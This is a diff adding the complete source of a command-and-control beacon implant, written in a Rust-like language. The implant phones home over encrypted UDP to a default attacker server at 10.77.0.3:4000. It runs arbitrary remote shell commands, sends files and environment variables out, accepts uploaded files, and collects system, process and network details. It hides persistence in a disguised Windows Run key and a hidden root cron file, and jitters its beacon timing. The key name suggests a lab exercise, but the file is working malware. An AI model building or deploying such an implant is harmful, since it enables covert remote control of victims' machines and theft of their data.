@@ -1,0 +1,537 @@
+// C2 beacon: KCP over UDP, encrypted with ChaCha20-Poly1305, single static binary.
+namespace c2.beacon
+
+const VERSION: str = "1.0"
+
+fn arg_value(args: Vec<str>, name: str, fallback: str) -> str {
+    for i in 0..args.len() {
+        if args[i] == name && i + 1 < args.len() {
+            return args[i + 1].clone()
+        }
+    }
+    fallback.clone()
+}
+
+fn parse_u64_or(s: str, fallback: u64) -> u64 {
+    let v = std.num.parse_u64(s) catch { _ => { return fallback } }
+    v
+}
+
+fn run_cmd(command: str, timeout_ns: u64) -> std.sys.Output needs { std.sys.Process } fails { std.sys.IoError } {
+    let cmd = if std.os.windows() { std.sys.command("cmd.exe") } else { std.sys.command("/bin/sh") }
+    if std.os.windows() {
+        std.sys.arg(mut cmd, "/C")
+    } else {
+        std.sys.arg(mut cmd, "-c")
+    }
+    std.sys.arg(mut cmd, command)
+    std.sys.timeout(mut cmd, timeout_ns)
+    std.sys.Process.run_status(cmd)?
+}
+
+fn status_text(s: std.sys.Exit) -> str {
+    match s {
+        std.sys.Exit.Code { code } => "exit $code",
+        std.sys.Exit.Signal { number } => "signal $number",
+        std.sys.Exit.Unknown => "exit ?",
+    }
+}
+
+fn cmd_output(command: str) -> Vec<u8> needs { std.sys.Process } {
+    let b = std.bytes.Bytes.with_capacity(1024)
+    let res: Option<std.sys.Output> = try { .Some(run_cmd(command, 60_000_000_000u64)?) } catch { _ => .None }
+    match res {
+        .Some(o) => {
+            b.push_str(o.stdout)
+            if o.stderr.len() > 0 {
+                b.push_str("\n[stderr]\n")
+                b.push_str(o.stderr)
+            }
+            b.push_str("\n[")
+            b.push_str(status_text(o.status))
+            if o.timed_out { b.push_str(", timed out") }
+            b.push_str("]\n")
+        },
+        .None => b.push_str("exec failed\n"),
+    }
+    if b.len() > 250000 {
+        b.truncate(250000)
+        b.push_str("\n[truncated at 250000 bytes]\n")
+    }
+    b.into_vec()
+}
+
+fn get_hostname() -> str needs { std.sys.Env } {
+    let h: str = try { std.sys.Env.hostname()? } catch { _ => "unknown" }
+    h
+}
+
+fn get_user() -> str needs { std.sys.Env } {
+    if std.os.windows() {
+        match std.sys.Env.var("USERNAME") {
+            .Some(u) => return u,
+            .None => { },
+        }
+    }
+    match std.sys.Env.var("USER") {
+        .Some(u) => u,
+        .None => match std.sys.Env.var("LOGNAME") {
+            .Some(u) => u,
+            .None => "unknown",
+        },
+    }
+}
+
+fn get_os_arch() -> (str, str) needs { std.sys.Process, std.sys.Env } {
+    if std.os.windows() {
+        let arch = match std.sys.Env.var("PROCESSOR_ARCHITECTURE") {
+            .Some(a) => if a == "AMD64" { "x86_64".clone() } else if a == "ARM64" { "aarch64".clone() } else { "x86".clone() },
+            .None => "x86_64".clone(),
+        }
+        return ("windows".clone(), arch)
+    }
+    let r: Option<std.sys.Output> = try { .Some(run_cmd("uname -s -m", 3_000_000_000u64)?) } catch { _ => .None }
+    match r {
+        .Some(o) => {
+            let parts = o.stdout.trim().split(" ")
+            if parts.len() >= 2 {
+                (parts[0].clone(), parts[1].clone())
+            } else {
+                ("linux".clone(), "x86_64".clone())
+            }
+        },
+        .None => ("linux".clone(), "x86_64".clone()),
+    }
+}
+
+fn get_ips() -> str needs { std.sys.Net } {
+    let out = std.bytes.Bytes.with_capacity(128)
+    let addrs: Vec<std.sys.Ipv4Addr> = try { std.sys.Net.local_addrs()? } catch { _ => Vec.new<std.sys.Ipv4Addr>() }
+    for a in addrs {
+        let t = a.text()
+        if t != "127.0.0.1" {
+            if out.len() > 0 { out.push_byte(',') }
+            out.push_str(t)
+        }
+    }
+    out.to_str() catch { _ => "" }
+}
+
+fn get_info() -> str needs { std.sys.Process } {
+    let info_cmd = if std.os.windows() { "whoami" } else { "id 2>/dev/null" }
+    let r: Option<std.sys.Output> = try { .Some(run_cmd(info_cmd, 3_000_000_000u64)?) } catch { _ => .None }
+    match r {
+        .Some(o) => o.stdout.trim().clone(),
+        .None => "",
+    }
+}
+
+fn list_dir(path: str) -> Vec<u8> needs { std.sys.Fs } {
+    let b = std.bytes.Bytes.with_capacity(1024)
+    let entries: Option<Vec<std.sys.DirEntry>> = try { .Some(std.sys.Fs.list(path)?) } catch { _ => .None }
+    match entries {
+        .Some(es) => {
+            for e in es {
+                let kind = match e.kind {
+                    std.sys.FileKind.Dir => "d",
+                    std.sys.FileKind.File => "-",
+                    std.sys.FileKind.Symlink => "l",
+                    std.sys.FileKind.Other => "?",
+                }
+                b.push_str(kind)
+                b.push_str(" ")
+                b.push_str(e.name)
+                b.push_str("\n")
+            }
+        },
+        .None => b.push_str("ls failed\n"),
+    }
+    b.into_vec()
+}
+
+fn read_file(path: str) -> Option<Vec<u8>> needs { std.sys.Fs } {
+    try { .Some(std.sys.Fs.read(path)?) } catch { _ => .None }
+}
+
+fn write_file(path: str, data: Vec<u8>) -> bool needs { std.sys.Fs } {
+    try {
+        std.sys.Fs.write(path, data)?
+        true
+    } catch {
+        _ => false,
+    }
+}
+
+fn env_list() -> Vec<u8> needs { std.sys.Env } {
+    let b = std.bytes.Bytes.with_capacity(2048)
+    for kv in std.sys.Env.vars() {
+        b.push_str(kv.0)
+        b.push_str("=")
+        b.push_str(kv.1)
+        b.push_str("\n")
+    }
+    b.into_vec()
+}
+
+fn persist(server: str, psk: str) -> Vec<u8> needs { std.sys.Process, std.sys.Fs } {
+    let b = std.bytes.Bytes.with_capacity(512)
+    let self_path = try { std.sys.Process.self_path()? } catch { _ => "" }
+    if self_path.len() == 0 {
+        b.push_str("persist failed: cannot resolve self path\n")
+        return b.into_vec()
+    }
+    let use_defaults = server == "10.77.0.3:4000" && psk == "blood-c2-lab-psk-2026"
+    if std.os.windows() {
+        let run_val = if use_defaults { self_path.clone() } else { "$self_path --server $server --psk $psk" }
+        let reg_cmd = "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v SystemHealth /t REG_SZ /d \"$run_val\" /f"
+        let res: Option<std.sys.Output> = try { .Some(run_cmd(reg_cmd, 10_000_000_000u64)?) } catch { _ => .None }
+        match res {
+            .Some(o) => {
+                match o.status {
+                    std.sys.Exit.Code { code } => if code == 0 {
+                        b.push_str("persist ok: HKCU Run\\SystemHealth\n")
+                    } else {
+                        b.push_str("persist failed: reg exit $code\n")
+                    },
+                    _ => b.push_str("persist failed: reg error\n"),
+                }
+            },
+            .None => b.push_str("persist failed: reg unavailable\n"),
+        }
+        return b.into_vec()
+    }
+    let line = if use_defaults {
+        "@reboot root $self_path\n"
+    } else {
+        "@reboot root $self_path --server $server --psk $psk\n"
+    }
+    let target = "/etc/cron.d/.systemd-helper"
+    let ok = write_file(target, std.bytes.of_str(line))
+    if ok {
+        b.push_str("persist ok: $target\n")
+    } else {
+        b.push_str("persist failed: cannot write $target\n")
+    }
+    b.into_vec()
+}
+
+fn execute_task(t: c2.msg.TaskMsg, server: str, psk: str) -> c2.msg.ResultMsg needs { std.sys.Process, std.sys.Fs, std.sys.Env, std.sys.Net } {
+    let out = std.bytes.Bytes.with_capacity(1024)
+    let mut_status: u8 = 0
+    let a1 = t.arg1.to_str() catch { _ => "" }
+    let a2 = t.arg2.to_str() catch { _ => "" }
+    match t.op {
+        c2.msg.OP_EXEC => {
+            let cmd = std.bytes.Bytes.with_capacity(1024)
+            cmd.push_str(a1)
+            let o = cmd_output(cmd.to_str() catch { _ => "" })
+            out.push_bytes(o)
+        },
+        c2.msg.OP_LS => {
+            let path = if a1.len() == 0 { "." } else { a1 }
+            out.push_bytes(list_dir(path))
+        },
+        c2.msg.OP_DOWNLOAD => {
+            let data = read_file(a1)
+            match data {
+                .Some(d) => {
+                    if d.len() > 300000 {
+                        mut_status = 1
+                        out.push_str("download failed: file too large (${d.len()} bytes, max 300000)\n")
+                    } else {
+                        out.push_bytes(d.view_of())
+                    }
+                },
+                .None => {
+                    mut_status = 1
+                    out.push_str("download failed: $a1\n")
+                },
+            }
+        },
+        c2.msg.OP_UPLOAD => {
+            if write_file(a1, t.arg2) {
+                out.push_str("uploaded ${t.arg2.len()} bytes to $a1\n")
+            } else {
+                mut_status = 1
+                out.push_str("upload failed: $a1\n")
+            }
+        },
+        c2.msg.OP_SYSINFO => {
+            let oa = get_os_arch()
+            out.push_str("hostname: ${get_hostname()}\n")
+            out.push_str("user: ${get_user()}\n")
+            out.push_str("os: ${oa.0}\n")
+            out.push_str("arch: ${oa.1}\n")
+            out.push_str("pid: ${std.sys.Process.pid()}\n")
+            out.push_str("ips: ${get_ips()}\n")
+            out.push_str("id: ${get_info()}\n")
+            out.push_str("version: $VERSION\n")
+        },
+        c2.msg.OP_PS => {
+            if std.os.windows() {
+                out.push_bytes(cmd_output("tasklist"))
+            } else {
+                out.push_bytes(cmd_output("ps aux 2>/dev/null || ps -ef 2>/dev/null"))
+            }
+        },
+        c2.msg.OP_NETSTAT => {
+            if std.os.windows() {
+                out.push_bytes(cmd_output("ipconfig /all & netstat -ano"))
+            } else {
+                out.push_bytes(cmd_output("ip addr 2>/dev/null; echo ---; ip route 2>/dev/null"))
+            }
+        },
+        c2.msg.OP_SLEEP => {
+            let ms = parse_u64_or(a1, 5000u64)
+            let jit = parse_u64_or(a2, 20u64)
+            out.push_str("sleep set to $ms ms, jitter $jit%\n")
+        },
+        c2.msg.OP_EXIT => {
+            out.push_str("exiting\n")
+        },
+        c2.msg.OP_PERSIST => {
+            out.push_bytes(persist(server, psk))
+        },
+        c2.msg.OP_CAT => {
+            let txt: Option<str> = try { .Some(std.sys.Fs.read_text(a1)?) } catch { _ => .None }
+            match txt {
+                .Some(s) => out.push_str(s),
+                .None => {
+                    mut_status = 1
+                    out.push_str("cat failed: $a1\n")
+                },
+            }
+        },
+        c2.msg.OP_ENV => out.push_bytes(env_list()),
+        _ => {
+            mut_status = 1
+            out.push_str("unknown op ${t.op}\n")
+        },
+    }
+    c2.msg.ResultMsg { task_id: t.task_id, status: mut_status, output: out.into_vec() }
+}
+
+fn jitter_add(base_ms: u64, jitter_pct: u64) -> u64 needs { std.sys.Random } fails { std.os.Errno } {
+    if jitter_pct == 0 { return base_ms }
+    let r = std.sys.Random.bytes(4)?
+    let v = r[0].to_u64() | (r[1].to_u64() << 8) | (r[2].to_u64() << 16) | (r[3].to_u64() << 24)
+    let extra = (base_ms * (jitter_pct % 100u64) * (v % 1000u64)) / 100_000u64
+    base_ms + extra
+}
+
+pub fn main() fails { std.sys.IoError, std.Malformed, std.os.Errno } {
+    provide { std.sys.Host } {
+        let args = std.os.args()
+        let server_addr = arg_value(args, "--server", "10.77.0.3:4000")
+        let psk = arg_value(args, "--psk", "blood-c2-lab-psk-2026")
+        let sleep_arg = arg_value(args, "--sleep", "5000")
+        let jitter_arg = arg_value(args, "--jitter", "20")
+        let id_seed_arg = arg_value(args, "--id", "")
+        let run_seconds = parse_u64_or(arg_value(args, "--run-seconds", "0"), 0u64)
+        let sleep_ms = parse_u64_or(sleep_arg, 5000u64)
+        let mut_jitter = parse_u64_or(jitter_arg, 20u64).to_u8()
+        let jitter_u64 = parse_u64_or(jitter_arg, 20u64)
+
+        let hostname = get_hostname()
+        let username = get_user()
+        let oa = get_os_arch()
+        let seed = if id_seed_arg.len() > 0 {
+            id_seed_arg
+        } else {
+            let mid = std.sys.Fs.read_text("/etc/machine-id") catch { _ => "".clone() }
+            "$hostname:${mid.trim()}"
+        }
+        let beacon_id = c2.wire.session_from(psk, "beacon:$seed")
+        // fresh session id each run so KCP sequence state starts clean
+        let rb = std.sys.Random.bytes(8)?
+        let session_id: u64 = rb[0].to_u64()
+            | (rb[1].to_u64() << 8) | (rb[2].to_u64() << 16) | (rb[3].to_u64() << 24)
+            | (rb[4].to_u64() << 32) | (rb[5].to_u64() << 40) | (rb[6].to_u64() << 48) | (rb[7].to_u64() << 56)
+        let conv = (session_id & 0xFFFF_FFFFu64).to_u32()
+
+        let srv = std.sys.SocketAddr.parse(server_addr)?
+        let fd = std.sys.bind_udp(std.sys.SocketAddr.parse("0.0.0.0:0")?)?
+        defer std.sys.Net.close_quiet(fd)
+        std.sys.Net.set_nonblocking(fd, true)?
+
+        let kcp = c2.kcp.Kcp.new(conv)
+        let rx = std.bytes.Bytes.with_capacity(2048)
+
+        let hello = c2.msg.Hello {
+            beacon_id,
+            hostname: hostname.clone(),
+            username: username.clone(),
+            os: oa.0.clone(),
+            arch: oa.1.clone(),
+            pid: std.sys.Process.pid(),
+            ips: get_ips(),
+            info: get_info(),
+            sleep_ms: sleep_ms.to_u32(),
+            jitter: mut_jitter,
+        }
+        let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(hello))
+
+        let start_ms = c2.kcp.now_ms()
+        let next_poll: u64 = 0
+        let last_hello: u64 = start_ms.to_u64()
+        let last_rx: u64 = start_ms.to_u64()
+        let last_msg: u64 = start_ms.to_u64()
+        let got_ack = false
+        let should_exit = false
+        let exit_deadline: u64 = 0
+        loop {
+            let now = c2.kcp.now_ms()
+            let now64 = now.to_u64()
+            // receive packets
+            loop {
+                rx.clear()
+                let info_opt: Option<std.sys.DatagramInfo> = try {
+                    .Some(std.sys.Net.recv_from(fd, mut rx, 2048)?)
+                } catch {
+                    std.sys.IoError { kind: .WouldBlock, .. } => .None,
+                    _ => .None,
+                }
+                match info_opt {
+                    .Some(info) => {
+                        let pkt = rx.view_of()[0..info.len]
+                        let plain = c2.wire.unpack(psk, pkt)
+                        match plain {
+                            .Some(p) => {
+                                if p.0 == session_id {
+                                    last_rx = now64
+                                    c2.kcp.input(mut kcp, p.1.view_of(), now)
+                                }
+                            },
+                            .None => { },
+                        }
+                    },
+                    .None => break,
+                }
+            }
+            // process received KCP messages
+            loop {
+                let msg_opt = c2.kcp.recv(mut kcp)
+                match msg_opt {
+                    .Some(mb) => {
+                        let msg = c2.msg.decode(move mb)
+                        if msg.is_some() { last_msg = now64 }
+                        match msg {
+                            .Some(m) => match m {
+                                c2.msg.Message.HelloAck(a) => {
+                                    got_ack = true
+                                    let _ = a
+                                },
+                                c2.msg.Message.Config(c) => {
+                                    let _ = c
+                                },
+                                c2.msg.Message.Task(t) => {
+                                    let op = t.op
+                                    if op == c2.msg.OP_SLEEP {
+                                        let a1 = t.arg1.to_str() catch { _ => "5000" }
+                                        let a2 = t.arg2.to_str() catch { _ => "20" }
+                                        sleep_ms = parse_u64_or(a1, sleep_ms)
+                                        jitter_u64 = parse_u64_or(a2, jitter_u64)
+                                        mut_jitter = jitter_u64.to_u8()
+                                    }
+                                    let res = execute_task(t, server_addr, psk)
+                                    let _ = c2.kcp.send(mut kcp, c2.msg.encode_result(res))
+                                    if op == c2.msg.OP_SLEEP {
+                                        let nh = c2.msg.Hello {
+                                            beacon_id,
+                                            hostname: hostname.clone(),
+                                            username: username.clone(),
+                                            os: oa.0.clone(),
+                                            arch: oa.1.clone(),
+                                            pid: std.sys.Process.pid(),
+                                            ips: get_ips(),
+                                            info: get_info(),
+                                            sleep_ms: sleep_ms.to_u32(),
+                                            jitter: mut_jitter,
+                                        }
+                                        let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(nh))
+                                    }
+                                    if op == c2.msg.OP_EXIT {
+                                        should_exit = true
+                                        exit_deadline = now64 + 800
+                                    }
+                                },
+                                c2.msg.Message.Ping(bid) => {
+                                    let _ = c2.kcp.send(mut kcp, c2.msg.encode_pong(bid))
+                                },
+                                _ => { },
+                            },
+                            .None => { },
+                        }
+                    },
+                    .None => break,
+                }
+            }
+            let dead_after = sleep_ms * 2u64 + 8_000u64
+            if now64 > last_msg + dead_after {
+                // server unreachable / restarted: start a fresh KCP session and re-announce
+                let rb2 = std.sys.Random.bytes(8)?
+                session_id = rb2[0].to_u64()
+                    | (rb2[1].to_u64() << 8) | (rb2[2].to_u64() << 16) | (rb2[3].to_u64() << 24)
+                    | (rb2[4].to_u64() << 32) | (rb2[5].to_u64() << 40) | (rb2[6].to_u64() << 48) | (rb2[7].to_u64() << 56)
+                conv = (session_id & 0xFFFF_FFFFu64).to_u32()
+                kcp = c2.kcp.Kcp.new(conv)
+                got_ack = false
+                last_rx = now64
+                last_msg = now64
+                last_hello = now64
+                next_poll = 0
+                let nh = c2.msg.Hello {
+                    beacon_id,
+                    hostname: hostname.clone(),
+                    username: username.clone(),
+                    os: oa.0.clone(),
+                    arch: oa.1.clone(),
+                    pid: std.sys.Process.pid(),
+                    ips: get_ips(),
+                    info: get_info(),
+                    sleep_ms: sleep_ms.to_u32(),
+                    jitter: mut_jitter,
+                }
+                let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(nh))
+            }
+            let hello_gap = if got_ack { 30_000u64 } else { 1_500u64 }
+            if now64 >= last_hello + hello_gap {
+                let nh = c2.msg.Hello {
+                    beacon_id,
+                    hostname: hostname.clone(),
+                    username: username.clone(),
+                    os: oa.0.clone(),
+                    arch: oa.1.clone(),
+                    pid: std.sys.Process.pid(),
+                    ips: get_ips(),
+                    info: get_info(),
+                    sleep_ms: sleep_ms.to_u32(),
+                    jitter: mut_jitter,
+                }
+                let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(nh))
+                last_hello = now64
+            }
+            // periodic poll
+            if now64 >= next_poll {
+                let _ = c2.kcp.send(mut kcp, c2.msg.encode_poll(beacon_id))
+                let delay = jitter_add(sleep_ms, jitter_u64) catch { _ => sleep_ms }
+                next_poll = now64 + delay
+            }
+            // flush KCP
+            let outs = c2.kcp.update(mut kcp, now)
+            for d in outs {
+                let pkt = c2.wire.pack(psk, session_id, d.view_of()) catch { _ => Vec.new<u8>() }
+                if pkt.len() > 0 {
+                    let _ = std.sys.Net.send_to(fd, srv, pkt) catch { _ => 0u64 }
+                }
+            }
+            if should_exit && now64 >= exit_deadline {
+                break
+            }
+            if run_seconds > 0 && now64 >= start_ms.to_u64() + run_seconds * 1000u64 {
+                break
+            }
+            std.sys.Clock.sleep(std.time.millis(10))
+        }
+    }
+}
